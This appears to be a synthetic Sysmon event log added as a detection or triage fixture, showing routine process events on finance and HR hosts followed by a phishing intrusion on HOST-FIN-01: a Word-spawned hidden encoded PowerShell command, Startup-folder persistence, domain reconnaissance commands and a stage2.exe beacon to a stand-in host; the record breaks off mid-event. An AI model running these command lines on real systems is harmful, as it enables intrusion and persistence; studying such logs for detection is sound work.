@@ -1,0 +1,617 @@
+<?xml version="1.0" encoding="utf-8"?>
+<Events>
+  <Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event">
+    <System>
+      <Provider Name="Microsoft-Windows-Sysmon" />
+      <EventID>1</EventID>
+      <TimeCreated SystemTime="2026-04-02T08:30:00Z" />
+      <EventRecordID>10401</EventRecordID>
+      <Channel>Microsoft-Windows-Sysmon/Operational</Channel>
+      <Computer>HOST-FIN-01</Computer>
+    </System>
+    <EventData>
+      <Data Name="User">mchen</Data>
+      <Data Name="Image">C:\Program Files\App\chrome.exe</Data>
+      <Data Name="ParentImage">C:\Windows\explorer.exe</Data>
+      <Data Name="CommandLine">&quot;chrome.exe&quot; --profile-directory=Default</Data>
+      <Data Name="Hashes">SHA256=f669f9588b03d3ca4d4ee510adfa4866e1c431820e61d831b0b30961fe39d6f0</Data>
+    </EventData>
+  </Event>
+  <Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event">
+    <System>
+      <Provider Name="Microsoft-Windows-Sysmon" />
+      <EventID>1</EventID>
+      <TimeCreated SystemTime="2026-04-02T08:30:45Z" />
+      <EventRecordID>10402</EventRecordID>
+      <Channel>Microsoft-Windows-Sysmon/Operational</Channel>
+      <Computer>HOST-FIN-01</Computer>
+    </System>
+    <EventData>
+      <Data Name="User">mchen</Data>
+      <Data Name="Image">C:\Program Files\App\Teams.exe</Data>
+      <Data Name="ParentImage">C:\Windows\explorer.exe</Data>
+      <Data Name="CommandLine">&quot;Teams.exe&quot; --process-start-args=&quot;--system-initiated&quot;</Data>
+      <Data Name="Hashes">SHA256=ab0952506686a5f9263c5ae5327079ffa51dc5aae259731f46d467dd76715ea0</Data>
+    </EventData>
+  </Event>
+  <Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event">
+    <System>
+      <Provider Name="Microsoft-Windows-Sysmon" />
+      <EventID>1</EventID>
+      <TimeCreated SystemTime="2026-04-02T08:31:30Z" />
+      <EventRecordID>10403</EventRecordID>
+      <Channel>Microsoft-Windows-Sysmon/Operational</Channel>
+      <Computer>HOST-FIN-01</Computer>
+    </System>
+    <EventData>
+      <Data Name="User">mchen</Data>
+      <Data Name="Image">C:\Program Files\App\EXCEL.EXE</Data>
+      <Data Name="ParentImage">C:\Windows\explorer.exe</Data>
+      <Data Name="CommandLine">&quot;EXCEL.EXE&quot; &quot;C:\Users\mchen\Documents\Q1_Ledger.xlsx&quot;</Data>
+      <Data Name="Hashes">SHA256=a636fce980900dfab55ef04d0c1f71040dab60ecaf9b14c7ee7079414efe2bed</Data>
+    </EventData>
+  </Event>
+  <Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event">
+    <System>
+      <Provider Name="Microsoft-Windows-Sysmon" />
+      <EventID>1</EventID>
+      <TimeCreated SystemTime="2026-04-02T08:32:15Z" />
+      <EventRecordID>10404</EventRecordID>
+      <Channel>Microsoft-Windows-Sysmon/Operational</Channel>
+      <Computer>HOST-FIN-02</Computer>
+    </System>
+    <EventData>
+      <Data Name="User">jnguyen</Data>
+      <Data Name="Image">C:\Program Files\App\chrome.exe</Data>
+      <Data Name="ParentImage">C:\Windows\explorer.exe</Data>
+      <Data Name="CommandLine">&quot;chrome.exe&quot; --type=renderer</Data>
+      <Data Name="Hashes">SHA256=3cb8b4e49d82566a14debd70128c4bccf457f7daec9799aef51c75d64666e812</Data>
+    </EventData>
+  </Event>
+  <Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event">
+    <System>
+      <Provider Name="Microsoft-Windows-Sysmon" />
+      <EventID>1</EventID>
+      <TimeCreated SystemTime="2026-04-02T08:33:00Z" />
+      <EventRecordID>10405</EventRecordID>
+      <Channel>Microsoft-Windows-Sysmon/Operational</Channel>
+      <Computer>HOST-FIN-02</Computer>
+    </System>
+    <EventData>
+      <Data Name="User">jnguyen</Data>
+      <Data Name="Image">C:\Program Files\App\OneDrive.exe</Data>
+      <Data Name="ParentImage">C:\Windows\explorer.exe</Data>
+      <Data Name="CommandLine">&quot;OneDrive.exe&quot; /background</Data>
+      <Data Name="Hashes">SHA256=413da9895edf031790e0992884db7420d4490a0a1b319684d56c2d0d752a5ff3</Data>
+    </EventData>
+  </Event>
+  <Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event">
+    <System>
+      <Provider Name="Microsoft-Windows-Sysmon" />
+      <EventID>1</EventID>
+      <TimeCreated SystemTime="2026-04-02T08:33:45Z" />
+      <EventRecordID>10406</EventRecordID>
+      <Channel>Microsoft-Windows-Sysmon/Operational</Channel>
+      <Computer>HOST-HR-03</Computer>
+    </System>
+    <EventData>
+      <Data Name="User">lpatel</Data>
+      <Data Name="Image">C:\Program Files\App\outlook.exe</Data>
+      <Data Name="ParentImage">C:\Windows\explorer.exe</Data>
+      <Data Name="CommandLine">&quot;outlook.exe&quot; /recycle</Data>
+      <Data Name="Hashes">SHA256=71f9382290f4923cb95029e218c89962501b115f8914ee13caae8f98300badf9</Data>
+    </EventData>
+  </Event>
+  <Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event">
+    <System>
+      <Provider Name="Microsoft-Windows-Sysmon" />
+      <EventID>1</EventID>
+      <TimeCreated SystemTime="2026-04-02T08:34:30Z" />
+      <EventRecordID>10407</EventRecordID>
+      <Channel>Microsoft-Windows-Sysmon/Operational</Channel>
+      <Computer>HOST-FIN-01</Computer>
+    </System>
+    <EventData>
+      <Data Name="User">mchen</Data>
+      <Data Name="Image">C:\Program Files\App\chrome.exe</Data>
+      <Data Name="ParentImage">C:\Windows\explorer.exe</Data>
+      <Data Name="CommandLine">&quot;chrome.exe&quot; --profile-directory=Default</Data>
+      <Data Name="Hashes">SHA256=d63ed1c303f25f23f7ed60fcaa821831f4b1155b3a971bf485eddf4cd68861ef</Data>
+    </EventData>
+  </Event>
+  <Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event">
+    <System>
+      <Provider Name="Microsoft-Windows-Sysmon" />
+      <EventID>1</EventID>
+      <TimeCreated SystemTime="2026-04-02T08:35:15Z" />
+      <EventRecordID>10408</EventRecordID>
+      <Channel>Microsoft-Windows-Sysmon/Operational</Channel>
+      <Computer>HOST-FIN-01</Computer>
+    </System>
+    <EventData>
+      <Data Name="User">mchen</Data>
+      <Data Name="Image">C:\Program Files\App\Teams.exe</Data>
+      <Data Name="ParentImage">C:\Windows\explorer.exe</Data>
+      <Data Name="CommandLine">&quot;Teams.exe&quot; --process-start-args=&quot;--system-initiated&quot;</Data>
+      <Data Name="Hashes">SHA256=897172511e1ecf7a9e5e95dd92d04e90e13be31620f23f005ac5b1468453480e</Data>
+    </EventData>
+  </Event>
+  <Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event">
+    <System>
+      <Provider Name="Microsoft-Windows-Sysmon" />
+      <EventID>1</EventID>
+      <TimeCreated SystemTime="2026-04-02T08:36:00Z" />
+      <EventRecordID>10409</EventRecordID>
+      <Channel>Microsoft-Windows-Sysmon/Operational</Channel>
+      <Computer>HOST-FIN-01</Computer>
+    </System>
+    <EventData>
+      <Data Name="User">mchen</Data>
+      <Data Name="Image">C:\Program Files\App\EXCEL.EXE</Data>
+      <Data Name="ParentImage">C:\Windows\explorer.exe</Data>
+      <Data Name="CommandLine">&quot;EXCEL.EXE&quot; &quot;C:\Users\mchen\Documents\Q1_Ledger.xlsx&quot;</Data>
+      <Data Name="Hashes">SHA256=be44bf51d3e5e7e7d533fac569ffeedfc728ca7d2be34e9e3d2bba6ba820a031</Data>
+    </EventData>
+  </Event>
+  <Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event">
+    <System>
+      <Provider Name="Microsoft-Windows-Sysmon" />
+      <EventID>1</EventID>
+      <TimeCreated SystemTime="2026-04-02T08:36:45Z" />
+      <EventRecordID>10410</EventRecordID>
+      <Channel>Microsoft-Windows-Sysmon/Operational</Channel>
+      <Computer>HOST-FIN-02</Computer>
+    </System>
+    <EventData>
+      <Data Name="User">jnguyen</Data>
+      <Data Name="Image">C:\Program Files\App\chrome.exe</Data>
+      <Data Name="ParentImage">C:\Windows\explorer.exe</Data>
+      <Data Name="CommandLine">&quot;chrome.exe&quot; --type=renderer</Data>
+      <Data Name="Hashes">SHA256=2bea41b8de223b49a61c8f4fa9804568a50b6bcd4a499f67cf8ea67792c3efa8</Data>
+    </EventData>
+  </Event>
+  <Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event">
+    <System>
+      <Provider Name="Microsoft-Windows-Sysmon" />
+      <EventID>1</EventID>
+      <TimeCreated SystemTime="2026-04-02T08:37:30Z" />
+      <EventRecordID>10411</EventRecordID>
+      <Channel>Microsoft-Windows-Sysmon/Operational</Channel>
+      <Computer>HOST-FIN-02</Computer>
+    </System>
+    <EventData>
+      <Data Name="User">jnguyen</Data>
+      <Data Name="Image">C:\Program Files\App\OneDrive.exe</Data>
+      <Data Name="ParentImage">C:\Windows\explorer.exe</Data>
+      <Data Name="CommandLine">&quot;OneDrive.exe&quot; /background</Data>
+      <Data Name="Hashes">SHA256=8bb01f30e821f2c36f750f4952f697d91d352e202e1c25c0624f55e014f85c6b</Data>
+    </EventData>
+  </Event>
+  <Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event">
+    <System>
+      <Provider Name="Microsoft-Windows-Sysmon" />
+      <EventID>1</EventID>
+      <TimeCreated SystemTime="2026-04-02T08:38:15Z" />
+      <EventRecordID>10412</EventRecordID>
+      <Channel>Microsoft-Windows-Sysmon/Operational</Channel>
+      <Computer>HOST-HR-03</Computer>
+    </System>
+    <EventData>
+      <Data Name="User">lpatel</Data>
+      <Data Name="Image">C:\Program Files\App\outlook.exe</Data>
+      <Data Name="ParentImage">C:\Windows\explorer.exe</Data>
+      <Data Name="CommandLine">&quot;outlook.exe&quot; /recycle</Data>
+      <Data Name="Hashes">SHA256=bccf5c76715b916bacfa3175e86be7eca6aa5ef83ff927b30e462df2804d3bb9</Data>
+    </EventData>
+  </Event>
+  <Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event">
+    <System>
+      <Provider Name="Microsoft-Windows-Sysmon" />
+      <EventID>1</EventID>
+      <TimeCreated SystemTime="2026-04-02T08:39:00Z" />
+      <EventRecordID>10413</EventRecordID>
+      <Channel>Microsoft-Windows-Sysmon/Operational</Channel>
+      <Computer>HOST-FIN-01</Computer>
+    </System>
+    <EventData>
+      <Data Name="User">mchen</Data>
+      <Data Name="Image">C:\Program Files\App\chrome.exe</Data>
+      <Data Name="ParentImage">C:\Windows\explorer.exe</Data>
+      <Data Name="CommandLine">&quot;chrome.exe&quot; --profile-directory=Default</Data>
+      <Data Name="Hashes">SHA256=0e800f831e8ab1cd38d6fb19cbe2e28106f8e63697501c2f37ad9b795d2774e9</Data>
+    </EventData>
+  </Event>
+  <Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event">
+    <System>
+      <Provider Name="Microsoft-Windows-Sysmon" />
+      <EventID>1</EventID>
+      <TimeCreated SystemTime="2026-04-02T08:39:45Z" />
+      <EventRecordID>10414</EventRecordID>
+      <Channel>Microsoft-Windows-Sysmon/Operational</Channel>
+      <Computer>HOST-FIN-01</Computer>
+    </System>
+    <EventData>
+      <Data Name="User">mchen</Data>
+      <Data Name="Image">C:\Program Files\App\Teams.exe</Data>
+      <Data Name="ParentImage">C:\Windows\explorer.exe</Data>
+      <Data Name="CommandLine">&quot;Teams.exe&quot; --process-start-args=&quot;--system-initiated&quot;</Data>
+      <Data Name="Hashes">SHA256=8c4167dc11bca257b48863ef2a40d41e10e5d4610b777f27879dfd102001bd36</Data>
+    </EventData>
+  </Event>
+  <Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event">
+    <System>
+      <Provider Name="Microsoft-Windows-Sysmon" />
+      <EventID>1</EventID>
+      <TimeCreated SystemTime="2026-04-02T08:40:30Z" />
+      <EventRecordID>10415</EventRecordID>
+      <Channel>Microsoft-Windows-Sysmon/Operational</Channel>
+      <Computer>HOST-FIN-01</Computer>
+    </System>
+    <EventData>
+      <Data Name="User">mchen</Data>
+      <Data Name="Image">C:\Program Files\App\EXCEL.EXE</Data>
+      <Data Name="ParentImage">C:\Windows\explorer.exe</Data>
+      <Data Name="CommandLine">&quot;EXCEL.EXE&quot; &quot;C:\Users\mchen\Documents\Q1_Ledger.xlsx&quot;</Data>
+      <Data Name="Hashes">SHA256=a5e29adbe87be3e95877582614d5b44f1774691edcf53ca30068b6148d734997</Data>
+    </EventData>
+  </Event>
+  <Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event">
+    <System>
+      <Provider Name="Microsoft-Windows-Sysmon" />
+      <EventID>1</EventID>
+      <TimeCreated SystemTime="2026-04-02T08:41:15Z" />
+      <EventRecordID>10416</EventRecordID>
+      <Channel>Microsoft-Windows-Sysmon/Operational</Channel>
+      <Computer>HOST-FIN-02</Computer>
+    </System>
+    <EventData>
+      <Data Name="User">jnguyen</Data>
+      <Data Name="Image">C:\Program Files\App\chrome.exe</Data>
+      <Data Name="ParentImage">C:\Windows\explorer.exe</Data>
+      <Data Name="CommandLine">&quot;chrome.exe&quot; --type=renderer</Data>
+      <Data Name="Hashes">SHA256=3e8e1da8ffd47768927f35e699c300e46112a09cd5f82caca0811d89a28cf3f0</Data>
+    </EventData>
+  </Event>
+  <Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event">
+    <System>
+      <Provider Name="Microsoft-Windows-Sysmon" />
+      <EventID>1</EventID>
+      <TimeCreated SystemTime="2026-04-02T08:42:00Z" />
+      <EventRecordID>10417</EventRecordID>
+      <Channel>Microsoft-Windows-Sysmon/Operational</Channel>
+      <Computer>HOST-FIN-02</Computer>
+    </System>
+    <EventData>
+      <Data Name="User">jnguyen</Data>
+      <Data Name="Image">C:\Program Files\App\OneDrive.exe</Data>
+      <Data Name="ParentImage">C:\Windows\explorer.exe</Data>
+      <Data Name="CommandLine">&quot;OneDrive.exe&quot; /background</Data>
+      <Data Name="Hashes">SHA256=ebc055046411c94510e253456b1c919381e5dd4185c8d3507d30508f1832e03a</Data>
+    </EventData>
+  </Event>
+  <Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event">
+    <System>
+      <Provider Name="Microsoft-Windows-Sysmon" />
+      <EventID>1</EventID>
+      <TimeCreated SystemTime="2026-04-02T08:42:45Z" />
+      <EventRecordID>10418</EventRecordID>
+      <Channel>Microsoft-Windows-Sysmon/Operational</Channel>
+      <Computer>HOST-HR-03</Computer>
+    </System>
+    <EventData>
+      <Data Name="User">lpatel</Data>
+      <Data Name="Image">C:\Program Files\App\outlook.exe</Data>
+      <Data Name="ParentImage">C:\Windows\explorer.exe</Data>
+      <Data Name="CommandLine">&quot;outlook.exe&quot; /recycle</Data>
+      <Data Name="Hashes">SHA256=c712467dfc495d5f66774bf09073fb5b0d686920a27d52938285b30b03657d59</Data>
+    </EventData>
+  </Event>
+  <Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event">
+    <System>
+      <Provider Name="Microsoft-Windows-Sysmon" />
+      <EventID>1</EventID>
+      <TimeCreated SystemTime="2026-04-02T08:43:30Z" />
+      <EventRecordID>10419</EventRecordID>
+      <Channel>Microsoft-Windows-Sysmon/Operational</Channel>
+      <Computer>HOST-FIN-01</Computer>
+    </System>
+    <EventData>
+      <Data Name="User">mchen</Data>
+      <Data Name="Image">C:\Program Files\App\chrome.exe</Data>
+      <Data Name="ParentImage">C:\Windows\explorer.exe</Data>
+      <Data Name="CommandLine">&quot;chrome.exe&quot; --profile-directory=Default</Data>
+      <Data Name="Hashes">SHA256=2e1e62348bf013d095f84006df650f3797ad582f19cff3dca20c964717c5de84</Data>
+    </EventData>
+  </Event>
+  <Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event">
+    <System>
+      <Provider Name="Microsoft-Windows-Sysmon" />
+      <EventID>1</EventID>
+      <TimeCreated SystemTime="2026-04-02T08:44:15Z" />
+      <EventRecordID>10420</EventRecordID>
+      <Channel>Microsoft-Windows-Sysmon/Operational</Channel>
+      <Computer>HOST-FIN-01</Computer>
+    </System>
+    <EventData>
+      <Data Name="User">mchen</Data>
+      <Data Name="Image">C:\Program Files\App\Teams.exe</Data>
+      <Data Name="ParentImage">C:\Windows\explorer.exe</Data>
+      <Data Name="CommandLine">&quot;Teams.exe&quot; --process-start-args=&quot;--system-initiated&quot;</Data>
+      <Data Name="Hashes">SHA256=cfae8848b7591f379af763a6bc5d8a87f22f0c64898a151e48a1732ad778628b</Data>
+    </EventData>
+  </Event>
+  <Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event">
+    <System>
+      <Provider Name="Microsoft-Windows-Sysmon" />
+      <EventID>1</EventID>
+      <TimeCreated SystemTime="2026-04-02T08:45:00Z" />
+      <EventRecordID>10421</EventRecordID>
+      <Channel>Microsoft-Windows-Sysmon/Operational</Channel>
+      <Computer>HOST-FIN-01</Computer>
+    </System>
+    <EventData>
+      <Data Name="User">mchen</Data>
+      <Data Name="Image">C:\Program Files\App\EXCEL.EXE</Data>
+      <Data Name="ParentImage">C:\Windows\explorer.exe</Data>
+      <Data Name="CommandLine">&quot;EXCEL.EXE&quot; &quot;C:\Users\mchen\Documents\Q1_Ledger.xlsx&quot;</Data>
+      <Data Name="Hashes">SHA256=32a209a969e6a248e136ad39b9844210795933df6f3ec0e3c1ec1b813588a5b0</Data>
+    </EventData>
+  </Event>
+  <Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event">
+    <System>
+      <Provider Name="Microsoft-Windows-Sysmon" />
+      <EventID>1</EventID>
+      <TimeCreated SystemTime="2026-04-02T08:45:45Z" />
+      <EventRecordID>10422</EventRecordID>
+      <Channel>Microsoft-Windows-Sysmon/Operational</Channel>
+      <Computer>HOST-FIN-02</Computer>
+    </System>
+    <EventData>
+      <Data Name="User">jnguyen</Data>
+      <Data Name="Image">C:\Program Files\App\chrome.exe</Data>
+      <Data Name="ParentImage">C:\Windows\explorer.exe</Data>
+      <Data Name="CommandLine">&quot;chrome.exe&quot; --type=renderer</Data>
+      <Data Name="Hashes">SHA256=6faed7ed5672407bfd3e623b01c4aa97842b8e0235fe892726ff1d4ce2d169c9</Data>
+    </EventData>
+  </Event>
+  <Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event">
+    <System>
+      <Provider Name="Microsoft-Windows-Sysmon" />
+      <EventID>1</EventID>
+      <TimeCreated SystemTime="2026-04-02T08:46:30Z" />
+      <EventRecordID>10423</EventRecordID>
+      <Channel>Microsoft-Windows-Sysmon/Operational</Channel>
+      <Computer>HOST-FIN-02</Computer>
+    </System>
+    <EventData>
+      <Data Name="User">jnguyen</Data>
+      <Data Name="Image">C:\Program Files\App\OneDrive.exe</Data>
+      <Data Name="ParentImage">C:\Windows\explorer.exe</Data>
+      <Data Name="CommandLine">&quot;OneDrive.exe&quot; /background</Data>
+      <Data Name="Hashes">SHA256=9e0710f0a46fbeaaa6879c3d478ea6e7357521aa12fec6a16e6ddb6ad101352f</Data>
+    </EventData>
+  </Event>
+  <Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event">
+    <System>
+      <Provider Name="Microsoft-Windows-Sysmon" />
+      <EventID>1</EventID>
+      <TimeCreated SystemTime="2026-04-02T08:47:15Z" />
+      <EventRecordID>10424</EventRecordID>
+      <Channel>Microsoft-Windows-Sysmon/Operational</Channel>
+      <Computer>HOST-HR-03</Computer>
+    </System>
+    <EventData>
+      <Data Name="User">lpatel</Data>
+      <Data Name="Image">C:\Program Files\App\outlook.exe</Data>
+      <Data Name="ParentImage">C:\Windows\explorer.exe</Data>
+      <Data Name="CommandLine">&quot;outlook.exe&quot; /recycle</Data>
+      <Data Name="Hashes">SHA256=7616844610ca6a2089056f0e99ca633c134593ab78d5465779d3dc535e4e2c49</Data>
+    </EventData>
+  </Event>
+  <Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event">
+    <System>
+      <Provider Name="Microsoft-Windows-Sysmon" />
+      <EventID>1</EventID>
+      <TimeCreated SystemTime="2026-04-02T08:48:00Z" />
+      <EventRecordID>10425</EventRecordID>
+      <Channel>Microsoft-Windows-Sysmon/Operational</Channel>
+      <Computer>HOST-FIN-01</Computer>
+    </System>
+    <EventData>
+      <Data Name="User">mchen</Data>
+      <Data Name="Image">C:\Program Files\App\chrome.exe</Data>
+      <Data Name="ParentImage">C:\Windows\explorer.exe</Data>
+      <Data Name="CommandLine">&quot;chrome.exe&quot; --profile-directory=Default</Data>
+      <Data Name="Hashes">SHA256=99536567d01e8f4dc4a8d6cd0e0d4a6a49cae9c43aea68def32e2c5b616f4f41</Data>
+    </EventData>
+  </Event>
+  <Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event">
+    <System>
+      <Provider Name="Microsoft-Windows-Sysmon" />
+      <EventID>1</EventID>
+      <TimeCreated SystemTime="2026-04-02T08:48:45Z" />
+      <EventRecordID>10426</EventRecordID>
+      <Channel>Microsoft-Windows-Sysmon/Operational</Channel>
+      <Computer>HOST-FIN-01</Computer>
+    </System>
+    <EventData>
+      <Data Name="User">mchen</Data>
+      <Data Name="Image">C:\Program Files\App\Teams.exe</Data>
+      <Data Name="ParentImage">C:\Windows\explorer.exe</Data>
+      <Data Name="CommandLine">&quot;Teams.exe&quot; --process-start-args=&quot;--system-initiated&quot;</Data>
+      <Data Name="Hashes">SHA256=a73be438f393242f93463fbb41a139514cd4e527bb82a4c6580031fbb891c943</Data>
+    </EventData>
+  </Event>
+  <Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event">
+    <System>
+      <Provider Name="Microsoft-Windows-Sysmon" />
+      <EventID>1</EventID>
+      <TimeCreated SystemTime="2026-04-02T08:49:30Z" />
+      <EventRecordID>10427</EventRecordID>
+      <Channel>Microsoft-Windows-Sysmon/Operational</Channel>
+      <Computer>HOST-FIN-01</Computer>
+    </System>
+    <EventData>
+      <Data Name="User">mchen</Data>
+      <Data Name="Image">C:\Program Files\App\EXCEL.EXE</Data>
+      <Data Name="ParentImage">C:\Windows\explorer.exe</Data>
+      <Data Name="CommandLine">&quot;EXCEL.EXE&quot; &quot;C:\Users\mchen\Documents\Q1_Ledger.xlsx&quot;</Data>
+      <Data Name="Hashes">SHA256=1e7dc856d6efdd9562376ffd0d532aa8c85cec9aa709aec2daa1e9fbb8eecc1c</Data>
+    </EventData>
+  </Event>
+  <Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event">
+    <System>
+      <Provider Name="Microsoft-Windows-Sysmon" />
+      <EventID>1</EventID>
+      <TimeCreated SystemTime="2026-04-02T08:50:15Z" />
+      <EventRecordID>10428</EventRecordID>
+      <Channel>Microsoft-Windows-Sysmon/Operational</Channel>
+      <Computer>HOST-FIN-02</Computer>
+    </System>
+    <EventData>
+      <Data Name="User">jnguyen</Data>
+      <Data Name="Image">C:\Program Files\App\chrome.exe</Data>
+      <Data Name="ParentImage">C:\Windows\explorer.exe</Data>
+      <Data Name="CommandLine">&quot;chrome.exe&quot; --type=renderer</Data>
+      <Data Name="Hashes">SHA256=08829e46105adf64b93c55ce43c84108363ee55dcf9f18ee433f4737396cf2af</Data>
+    </EventData>
+  </Event>
+  <Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event">
+    <System>
+      <Provider Name="Microsoft-Windows-Sysmon" />
+      <EventID>1</EventID>
+      <TimeCreated SystemTime="2026-04-02T09:14:04Z" />
+      <EventRecordID>10429</EventRecordID>
+      <Channel>Microsoft-Windows-Sysmon/Operational</Channel>
+      <Computer>HOST-FIN-01</Computer>
+    </System>
+    <EventData>
+      <Data Name="User">mchen</Data>
+      <Data Name="Image">C:\Program Files\Microsoft Office\root\Office16\winword.exe</Data>
+      <Data Name="ParentImage">C:\Program Files\Microsoft Office\root\Office16\outlook.exe</Data>
+      <Data Name="CommandLine">&quot;C:\Program Files\Microsoft Office\root\Office16\winword.exe&quot; /n &quot;C:\Users\mchen\Downloads\Invoice_Q4_Urgent.docx&quot;</Data>
+      <Data Name="TargetFilename">C:\Users\mchen\Downloads\Invoice_Q4_Urgent.docx</Data>
+      <Data Name="Hashes">SHA256=a91059fdadb4c10d798d18757158082d3b9702b51c589ef9e46195ed4aca82bc</Data>
+    </EventData>
+  </Event>
+  <Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event">
+    <System>
+      <Provider Name="Microsoft-Windows-Sysmon" />
+      <EventID>1</EventID>
+      <TimeCreated SystemTime="2026-04-02T09:14:29Z" />
+      <EventRecordID>10430</EventRecordID>
+      <Channel>Microsoft-Windows-Sysmon/Operational</Channel>
+      <Computer>HOST-FIN-01</Computer>
+    </System>
+    <EventData>
+      <Data Name="User">mchen</Data>
+      <Data Name="Image">C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe</Data>
+      <Data Name="ParentImage">C:\Program Files\Microsoft Office\root\Office16\winword.exe</Data>
+      <Data Name="CommandLine">powershell.exe -NoP -W Hidden -EncodedCommand SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQA</Data>
+      <Data Name="Hashes">SHA256=d4ec4da11383bf6c6a70b34982805f6ed452c8a26e70b491cd17726aa694f863</Data>
+    </EventData>
+  </Event>
+  <Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event">
+    <System>
+      <Provider Name="Microsoft-Windows-Sysmon" />
+      <EventID>3</EventID>
+      <TimeCreated SystemTime="2026-04-02T09:14:35Z" />
+      <EventRecordID>10431</EventRecordID>
+      <Channel>Microsoft-Windows-Sysmon/Operational</Channel>
+      <Computer>HOST-FIN-01</Computer>
+    </System>
+    <EventData>
+      <Data Name="User">mchen</Data>
+      <Data Name="Image">C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe</Data>
+      <Data Name="SourceIp">10.14.2.35</Data>
+      <Data Name="SourcePort">52118</Data>
+      <Data Name="DestinationIp">198.51.100.77</Data>
+      <Data Name="DestinationPort">443</Data>
+      <Data Name="Protocol">tcp</Data>
+    </EventData>
+  </Event>
+  <Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event">
+    <System>
+      <Provider Name="Microsoft-Windows-Sysmon" />
+      <EventID>11</EventID>
+      <TimeCreated SystemTime="2026-04-02T09:15:02Z" />
+      <EventRecordID>10432</EventRecordID>
+      <Channel>Microsoft-Windows-Sysmon/Operational</Channel>
+      <Computer>HOST-FIN-01</Computer>
+    </System>
+    <EventData>
+      <Data Name="User">mchen</Data>
+      <Data Name="Image">C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe</Data>
+      <Data Name="TargetFilename">C:\Users\mchen\AppData\Roaming\Microsoft\Windows\Start Menu\Programs\Startup\updater.ps1</Data>
+      <Data Name="Hashes">SHA256=be4533b5ddcae89c0ef4db2c3dd65a736bed6f67301efbfbd58604bee4e0d421</Data>
+    </EventData>
+  </Event>
+  <Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event">
+    <System>
+      <Provider Name="Microsoft-Windows-Sysmon" />
+      <EventID>1</EventID>
+      <TimeCreated SystemTime="2026-04-02T09:15:18Z" />
+      <EventRecordID>10433</EventRecordID>
+      <Channel>Microsoft-Windows-Sysmon/Operational</Channel>
+      <Computer>HOST-FIN-01</Computer>
+    </System>
+    <EventData>
+      <Data Name="User">mchen</Data>
+      <Data Name="Image">C:\Windows\System32\cmd.exe</Data>
+      <Data Name="ParentImage">C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe</Data>
+      <Data Name="CommandLine">cmd.exe /c whoami /all &amp;&amp; nltest /domain_trusts &amp;&amp; net group &quot;Domain Admins&quot; /domain</Data>
+    </EventData>
+  </Event>
+  <Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event">
+    <System>
+      <Provider Name="Microsoft-Windows-Sysmon" />
+      <EventID>1</EventID>
+      <TimeCreated SystemTime="2026-04-02T09:15:40Z" />
+      <EventRecordID>10434</EventRecordID>
+      <Channel>Microsoft-Windows-Sysmon/Operational</Channel>
+      <Computer>HOST-FIN-01</Computer>
+    </System>
+    <EventData>
+      <Data Name="User">mchen</Data>
+      <Data Name="Image">C:\Users\mchen\AppData\Local\Temp\stage2.exe</Data>
+      <Data Name="ParentImage">C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe</Data>
+      <Data Name="CommandLine">C:\Users\mchen\AppData\Local\Temp\stage2.exe --beacon https://telemetry-sync.example/checkin</Data>
+      <Data Name="Hashes">SHA256=513b06f8e3ad0eee091f1686b67bfafee94edae570378862ccc33c484b34a40c</Data>
+    </EventData>
+  </Event>
+  <Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event">
+    <System>
+      <Provider Name="Microsoft-Windows-Sysmon" />
+      <EventID>3</EventID>
+      <TimeCreated SystemTime="2026-04-02T09:15:44Z" />
+      <EventRecordID>10435</EventRecordID>
+      <Channel>Microsoft-Windows-Sysmon/Operational</Channel>
+      <Computer>HOST-FIN-01</Computer>
+    </System>
+    <EventData>
+      <Data Name="User">mchen</Data>
+      <Data Name="Image">C:\Users\mchen\AppData\Local\Temp\stage2.exe</Data>
+      <Data Name="SourceIp">10.14.2.35</Data>
+      <Data Name="SourcePort">52140</Data>
+      <Data Name="DestinationIp">203.0.113.44</Data>
+      <Data Name="DestinationPort">8443</Data>
+      <Data Name="Protocol">tcp</Data>
+    </EventData>
+  </Event>
+  <Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event">
+    <System>
+      <Provider Name="Microsoft-Windows-Sysmon" />
+      <EventID>1</EventID>
+      <TimeCreated SystemTime="2026-04-02T09:16:20Z" />
+      <EventRecordID>10436</EventRecordID>
+      <Channel>Microsoft-Windows-Sysmon/Operational</Channel>
+      <Computer>HOST-FIN-01</Computer>
+    </System>
+    <EventData>
+      <Data Name="User">mchen</Data>
+      <Data Name="Image">C:\Windows\System32\rundll32.exe</Data>
+      <Data Name="ParentImage">C:\Users\mchen\AppData\Local\Temp\stage2.exe</Data>
